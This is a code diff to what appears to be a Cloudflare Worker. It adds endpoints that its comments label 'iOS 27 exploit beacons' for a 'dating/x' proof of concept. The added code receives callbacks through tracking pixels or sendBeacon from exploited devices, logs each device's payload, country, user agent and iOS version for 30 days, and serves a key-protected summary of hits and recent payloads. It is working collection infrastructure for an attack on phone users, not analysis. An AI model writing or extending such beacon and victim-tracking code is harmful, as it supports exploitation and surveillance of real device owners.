@@ -155,10 +155,90 @@ async function leads(url) {
   return json({ ok: true, count: out.length, leads: out.slice(0, 100) });
 }
 
+/* ===== iOS 27 exploit beacons (dating/x — sl0pra1n / d0wnp0ur PoC) =====
+   GET/POST /beacon/<tag>?<payload>   (Image GET ya navigator.sendBeacon)
+   KV key: bo|<day>|<hms>|<ios ver>|<tag>|<rand>   value: JSON {p:payload, c:country, ua} */
+function beaconTag(raw) {
+  let t = '';
+  try { t = decodeURIComponent(raw); } catch (e) { t = raw; }
+  t = String(t || '').replace(/[^A-Za-z0-9_\/.:-]/g, '').slice(0, 40);
+  return t || '-';
+}
+function iosVerFromUA(ua) {
+  const s = String(ua || '');
+  const m = /(?:CPU (?:iPhone )?OS|iPhone OS)\s+(\d+)[_.](\d+)(?:[_.](\d+))?/.exec(s);
+  if (m) return m[1] + '.' + m[2] + (m[3] ? '.' + m[3] : '');
+  const v = /Version\/(\d+)\.(\d+)(?:\.(\d+))?/.exec(s);
+  return v ? (v[1] + '.' + v[2] + (v[3] ? '.' + v[3] : '')) : '-';
+}
+const PIXEL_GIF = Uint8Array.from(atob('R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7'), c => c.charCodeAt(0));
+
+async function beacon(url, req) {
+  const tag = beaconTag(url.pathname.slice('/beacon/'.length));
+  let payload = '';
+  try { payload = decodeURIComponent((url.search || '').slice(1)); } catch (e) { payload = (url.search || '').slice(1); }
+  payload = String(payload || '').slice(0, 1200);
+  const iso = new Date().toISOString();
+  const day = iso.slice(0, 10);
+  const hms = iso.slice(11, 19).replace(/:/g, '');
+  const ver = iosVerFromUA(req.headers.get('User-Agent'));
+  const key = ['bo', day, hms, ver, tag, Math.random().toString(36).slice(2, 6)].join('|');
+  try {
+    await KV.put(key, JSON.stringify({
+      p: payload,
+      c: (req.cf && req.cf.country) || '-',
+      ua: String(req.headers.get('User-Agent') || '').slice(0, 200)
+    }), { expirationTtl: 60 * 60 * 24 * 30 });
+  } catch (e) {}
+  if (req.method === 'POST') return new Response(null, { status: 204, headers: CORS });
+  return new Response(PIXEL_GIF, { status: 200, headers: { ...CORS, 'Content-Type': 'image/gif', 'Cache-Control': 'no-store' } });
+}
+
+/* GET /beacons?k=<key>&hours=24 -> iOS 27 exploit beacon summary */
+async function beacons(url) {
+  if (url.searchParams.get('k') !== STATS_KEY) return json({ ok: false, err: 'forbidden' }, 403);
+  const hoursRaw = parseFloat(url.searchParams.get('hours') || '');
+  const useHours = isFinite(hoursRaw) && hoursRaw > 0;
+  const cutoff = useHours ? Date.now() - hoursRaw * 3600000 : 0;
+  const out = { hours: useHours ? hoursRaw : undefined, total: 0, byTag: {}, byVer: {}, byDay: {}, recent: [] };
+  const rows = [];
+  let cursor;
+  do {
+    const r = await KV.list({ prefix: 'bo|', cursor, limit: 1000 });
+    for (const k of r.keys) {
+      const parts = k.name.split('|');           // bo|day|hms|ver|tag|rand
+      if (parts.length < 6) continue;
+      const [, day, hms, ver, tag] = parts;
+      if (useHours) {
+        const ts = Date.parse(day + 'T' + hms.slice(0, 2) + ':' + hms.slice(2, 4) + ':' + hms.slice(4, 6) + 'Z');
+        if (!(ts >= cutoff)) continue;
+      }
+      out.total++;
+      out.byTag[tag] = (out.byTag[tag] || 0) + 1;
+      out.byVer[ver] = (out.byVer[ver] || 0) + 1;
+      out.byDay[day] = (out.byDay[day] || 0) + 1;
+      if (rows.length < 80) rows.push({ key: k.name, day, hms, ver, tag });
+    }
+    cursor = r.list_complete ? undefined : r.cursor;
+  } while (cursor && out.total < 20000);
+  rows.sort((a, b) => (a.key < b.key ? 1 : -1));
+  for (const rr of rows.slice(0, 30)) {
+    let p = '';
+    try {
+      const v = await KV.get(rr.key);
+      if (v) p = String((JSON.parse(v) || {}).p || '').slice(0, 180);
+    } catch (e) {}
+    out.recent.push({ t: rr.day + ' ' + rr.hms, v: rr.ver, tag: rr.tag, p });
+  }
+  return json({ ok: true, ...out });
+}
+
 addEventListener('fetch', event => {
   const req = event.request;
   if (req.method === 'OPTIONS') return event.respondWith(new Response(null, { status: 204, headers: CORS }));
   const url = new URL(req.url);
+  if (url.pathname.startsWith('/beacon/')) return event.respondWith(beacon(url, req));
+  if (url.pathname === '/beacons') return event.respondWith(beacons(url));
   if (url.pathname === '/track') return event.respondWith(track(url));
   if (url.pathname === '/stats') return event.respondWith(stats(url));
   if (url.pathname === '/lead') return event.respondWith(lead(url));
